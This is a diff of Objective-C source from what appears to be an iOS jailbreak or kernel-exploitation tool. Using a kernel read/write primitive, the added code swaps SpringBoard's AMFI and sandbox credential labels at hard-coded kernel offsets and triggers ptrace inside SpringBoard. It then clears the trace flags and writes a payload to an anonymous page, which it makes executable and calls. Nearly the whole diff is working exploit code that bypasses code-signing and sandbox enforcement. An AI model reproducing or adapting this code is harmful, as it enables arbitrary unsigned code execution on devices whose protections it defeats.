@@ -3917,6 +3917,19 @@ NSString *TCReconRunBatch(TCKernel *kernel, NSString *cmdText, NSString *docsDir
     return out;
 }
 
+static uint64_t EPBypassCredLabel(TCKernel *kernel, uint64_t proc) {
+    uint64_t procRO = 0, cred = 0, crRaw = 0;
+    if (!proc || !EPRead(kernel, proc + 0x18, &procRO, 8)) return 0;
+    procRO = EPNormalizePointer(procRO);
+    if (!EPIsKernelPointer(procRO) ||
+        !EPRead(kernel, procRO + 0x30, &cred, 8)) return 0;
+    cred = EPNormalizePointer(cred);
+    if (!EPIsKernelPointer(cred) ||
+        !EPRead(kernel, cred + 0x78, &crRaw, 8)) return 0;
+    uint64_t lab = EPNormalizePointer(crRaw);
+    return EPIsKernelPointer(lab) ? lab : 0;
+}
+
 /* Cross-task executable remap test: remap TweakCoreHook.dylib's __TEXT
  * segment from Hvrizxn into SpringBoard via mach_vm_remap (no file_check_mmap
  * / F_CHECK_LV hook in this path). Requires a task port for Hvrizxn obtained
@@ -4287,29 +4300,199 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
     BOOL mappedExec = remapOK && remapCode == 0 && targetAddr && found &&
         (postFlags & EPFlagCSMAssociated) && (prot & VM_PROT_EXECUTE) &&
         (!protectCalled || protectRet == 0);
-    TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPREMAP skip remap marker (mappedExec=%d csm=%u prot=0x%x); "
-        @"epilogue: read-only TXM state + cross-process EPMEM probe",
-        mappedExec, (postFlags & EPFlagCSMAssociated) ? 1 : 0, prot]);
-    {
-        uint64_t pmapRaw = 0, pmap = 0, txmRaw = 0, txm = 0, allows = 0;
-        (void)EPRead(kernel, map + 0x58, &pmapRaw, 8);
-        pmap = EPNormalizePointer(pmapRaw);
-        if (EPIsValidKernelVA(pmap))
-            (void)EPRead(kernel, pmap + 0x88, &txmRaw, 8);
-        txm = EPNormalizePointer(txmRaw);
-        BOOL txmRead = EPIsValidKernelVA(txm) &&
-            EPRead(kernel, txm + 0x30, &allows, 8);
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPXTM read-only map=0x%llx pmap=0x%llx txm=0x%llx read=%d "
-            @"allows=0x%llx bit0=%llu",
-            (unsigned long long)map, (unsigned long long)pmap,
-            (unsigned long long)txm, txmRead,
-            (unsigned long long)allows, (unsigned long long)(allows & 1)]);
-    }
-    EPFortniteProbe(kernel);
+    TCTweakCoreWatcherLog(@"EPREMAP starting EPBYPASS (cred label AMFI/sandbox swap + ptrace PT_TRACE_ME)");
     uint64_t markerRet = 0;
     BOOL markerOK = NO;
+    {
+        TCProcessInfo *selfInfo = [TCProcess.shared processForPID:getpid()];
+        TCProcessInfo *sbInfo = [TCProcess.shared processNamed:@"SpringBoard"];
+        uint64_t selfProc = selfInfo.procAddress;
+        uint64_t sbProc = sbInfo.procAddress;
+        uint64_t selfLab = EPBypassCredLabel(kernel, selfProc);
+        uint64_t sbLab = EPBypassCredLabel(kernel, sbProc);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPBYPASS procs self=0x%llx sb=0x%llx labs self=0x%llx sb=0x%llx",
+            (unsigned long long)selfProc, (unsigned long long)sbProc,
+            (unsigned long long)selfLab, (unsigned long long)sbLab]);
+        if (!EPIsKernelPointer(selfLab) || !EPIsKernelPointer(sbLab)) {
+            TCTweakCoreWatcherLog(@"EPBYPASS cred label unavailable");
+        } else {
+            uint64_t selfSlot0 = 0, sbSlot0 = 0, sbSlot1 = 0;
+            (void)EPRead(kernel, selfLab + 8, &selfSlot0, 8);
+            (void)EPRead(kernel, sbLab + 8, &sbSlot0, 8);
+            (void)EPRead(kernel, sbLab + 16, &sbSlot1, 8);
+            /* Pick a candidate process whose sandbox profile allows
+             * system-debug (mask bit26 set or NULL mask). */
+            uint64_t candSlot1 = 0;
+            NSString *candName = @"none";
+            NSArray<TCProcessInfo *> *cands =
+                EPCollectAllMaskTracerCandidates(kernel);
+            for (TCProcessInfo *ci in cands) {
+                if (ci.pid <= 1 || ci.pid == getpid() || ci.pid == 37) continue;
+                uint64_t cl = EPBypassCredLabel(kernel, ci.procAddress);
+                if (!EPIsKernelPointer(cl)) continue;
+                uint64_t s1 = 0;
+                if (!EPRead(kernel, cl + 16, &s1, 8)) continue;
+                s1 = EPNormalizePointer(s1);
+                if (!EPIsKernelPointer(s1)) continue;
+                candSlot1 = s1;
+                candName = ci.name ?: @"?";
+                break;
+            }
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPBYPASS slots selfSlot0=0x%llx sbSlot0=0x%llx sbSlot1=0x%llx "
+                @"cand=%@ candSlot1=0x%llx",
+                (unsigned long long)selfSlot0, (unsigned long long)sbSlot0,
+                (unsigned long long)sbSlot1, candName,
+                (unsigned long long)candSlot1]);
+            uint64_t pte0 = 0, pte1 = 0;
+            BOOL ok0 = EPKernelLeafInfo(kernel, sbLab + 8, &pte0);
+            BOOL ok1 = EPKernelLeafInfo(kernel, sbLab + 16, &pte1);
+            BOOL w0 = ok0 && (((pte0 >> 7) & 1) == 0);
+            BOOL w1 = ok1 && (((pte1 >> 7) & 1) == 0);
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPBYPASS pte slot0=0x%llx ok0=%d w0=%d slot1=0x%llx ok1=%d w1=%d",
+                (unsigned long long)pte0, ok0, w0,
+                (unsigned long long)pte1, ok1, w1]);
+            BOOL swapped0 = NO, swapped1 = NO;
+            if (w0 && selfSlot0) {
+                BOOL wr = [kernel writeBuffer:sbLab + 8 input:&selfSlot0 size:8];
+                uint64_t back = 0;
+                (void)EPRead(kernel, sbLab + 8, &back, 8);
+                swapped0 = wr && back == selfSlot0;
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPBYPASS swap slot0 wrote=%d back=0x%llx ok=%d",
+                    wr, (unsigned long long)back, swapped0]);
+            }
+            if (w1 && candSlot1) {
+                BOOL wr = [kernel writeBuffer:sbLab + 16 input:&candSlot1 size:8];
+                uint64_t back = 0;
+                (void)EPRead(kernel, sbLab + 16, &back, 8);
+                swapped1 = wr && back == candSlot1;
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPBYPASS swap slot1 wrote=%d back=0x%llx ok=%d",
+                    wr, (unsigned long long)back, swapped1]);
+            }
+            /* Run ptrace(PT_TRACE_ME) inside SpringBoard through Duo. */
+            uint64_t ptraceArgs[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+            uint64_t ptraceRet = ~0ULL;
+            NSError *ptraceErr = nil;
+            EPMsgbuf mbPt = EPMsgbufSnapshot(kernel);
+            BOOL ptraceCallOK = krw_duo_general_call_name("ptrace",
+                ptraceArgs, &ptraceRet, &ptraceErr);
+            EPLogMsgbufDelta(kernel, mbPt, @"EPBYPASS_PTRACE");
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPBYPASS ptrace TRACE_ME callOK=%d ret=0x%llx err=%@",
+                ptraceCallOK, (unsigned long long)ptraceRet,
+                ptraceErr.localizedDescription ?: @"none"]);
+            uint64_t allowsNow = 0;
+            BOOL allowsOK = EPReadProcTXMAllows(kernel, sbProc, &allowsNow);
+            uint32_t lf = [kernel read32OrZero:sbProc + 0x448];
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPBYPASS after ptrace txm=0x%llx allowsOK=%d allows=0x%llx "
+                @"bit0=%llu sbLflag=0x%x",
+                (unsigned long long)sbProc, allowsOK,
+                (unsigned long long)allowsNow,
+                (unsigned long long)(allowsNow & 1), lf]);
+            if (swapped1) {
+                (void)[kernel writeBuffer:sbLab + 16 input:&sbSlot1 size:8];
+                uint64_t back = 0;
+                (void)EPRead(kernel, sbLab + 16, &back, 8);
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPBYPASS restore slot1 back=0x%llx ok=%d",
+                    (unsigned long long)back, back == sbSlot1]);
+            }
+            if (swapped0) {
+                (void)[kernel writeBuffer:sbLab + 8 input:&sbSlot0 size:8];
+                uint64_t back = 0;
+                (void)EPRead(kernel, sbLab + 8, &back, 8);
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPBYPASS restore slot0 back=0x%llx ok=%d",
+                    (unsigned long long)back, back == sbSlot0]);
+            }
+            if (allowsOK && (allowsNow & 1)) {
+                /* Clear P_LTRACED/P_LSIGEXC set by PT_TRACE_ME. */
+                uint32_t fixed = lf & ~(0x400u | 0x800u);
+                if (fixed != lf) {
+                    (void)[kernel writeBuffer:sbProc + 0x448
+                                         input:&fixed size:4];
+                }
+                /* EPANON: anonymous page + mach_vm_protect RX + call. */
+                NSError *ae = nil;
+                uint64_t mmapArgs[8] = {0, 0x4000, 3 /* RW */,
+                    0x1002 /* PRIVATE|ANON */, (uint64_t)-1, 0, 0, 0};
+                uint64_t mapAddr = 0;
+                BOOL mapOK = krw_duo_general_call_name("mmap", mmapArgs,
+                                                       &mapAddr, &ae);
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPANON mmap ok=%d addr=0x%llx err=%@", mapOK,
+                    (unsigned long long)mapAddr,
+                    ae.localizedDescription ?: @"none"]);
+                if (mapOK && mapAddr && mapAddr <= 0x00007fffffffffffULL) {
+                    EPMsgbuf mbW = EPMsgbufSnapshot(kernel);
+                    BOOL wrote = krw_duo_general_write(mapAddr, kEPPayload,
+                                                       sizeof(kEPPayload), &ae);
+                    EPLogMsgbufDelta(kernel, mbW, @"EPANON_WRITE");
+                    uint8_t rd[8] = {0};
+                    NSError *re = nil;
+                    BOOL rdOK = krw_duo_general_read(mapAddr, rd, 8, &re);
+                    uint64_t rdb = 0;
+                    memcpy(&rdb, rd, 8);
+                    TCTweakCoreWatcherLog([NSString stringWithFormat:
+                        @"EPANON wrote=%d readOK=%d back=0x%016llx err=%@",
+                        wrote, rdOK, (unsigned long long)rdb,
+                        ae.localizedDescription ?: @"none"]);
+                    if (wrote) {
+                        uint64_t protArgs[8] = {(uint64_t)sbTaskPort, mapAddr,
+                            0x4000, 0, VM_PROT_READ | VM_PROT_EXECUTE,
+                            0, 0, 0};
+                        uint64_t pRet = ~0ULL;
+                        NSError *pe = nil;
+                        EPMsgbuf mbP = EPMsgbufSnapshot(kernel);
+                        BOOL pOK = krw_duo_general_call_name("mach_vm_protect",
+                            protArgs, &pRet, &pe);
+                        EPLogMsgbufDelta(kernel, mbP, @"EPANON_PROT");
+                        TCTweakCoreWatcherLog([NSString stringWithFormat:
+                            @"EPANON protect ok=%d ret=0x%x err=%@",
+                            pOK, (uint32_t)pRet,
+                            pe.localizedDescription ?: @"none"]);
+                        uint64_t aentry = 0;
+                        uint32_t aflags = 0, ascan = 0;
+                        BOOL afound = EPFindEntry(kernel, map, mapAddr,
+                                                  &aentry, &aflags, &ascan);
+                        TCTweakCoreWatcherLog([NSString stringWithFormat:
+                            @"EPANON entry found=%d entry=0x%llx scanned=%u %@",
+                            afound, (unsigned long long)aentry, ascan,
+                            EPDescribeFlags(aflags)]);
+                        uint32_t aprot =
+                            (aflags & EPFlagProtMask) >> EPFlagProtShift;
+                        BOOL execReady = pOK && (uint32_t)pRet == 0 && afound &&
+                            (aflags & EPFlagXNUUserDebug) &&
+                            (aprot & VM_PROT_EXECUTE);
+                        TCTweakCoreWatcherLog([NSString stringWithFormat:
+                            @"EPANON execReady=%d", execReady]);
+                        if (execReady) {
+                            uint64_t ares = 0;
+                            NSError *ce = nil;
+                            BOOL cOK = krw_duo_general_call_address(mapAddr,
+                                    NULL, &ares, &ce);
+                            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                                @"EPANON call ok=%d result=0x%llx err=%@",
+                                cOK, (unsigned long long)ares,
+                                ce.localizedDescription ?: @"none"]);
+                            if (cOK && (uint32_t)ares == 0x1337u) {
+                                markerOK = YES;
+                                markerRet = ares;
+                                entry = aentry;
+                                flags = aflags;
+                                targetAddr = mapAddr;
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
     {
         uint64_t freeArgs[8] = {scratch, 0, 0, 0, 0, 0, 0, 0};
         uint64_t fr = 0;
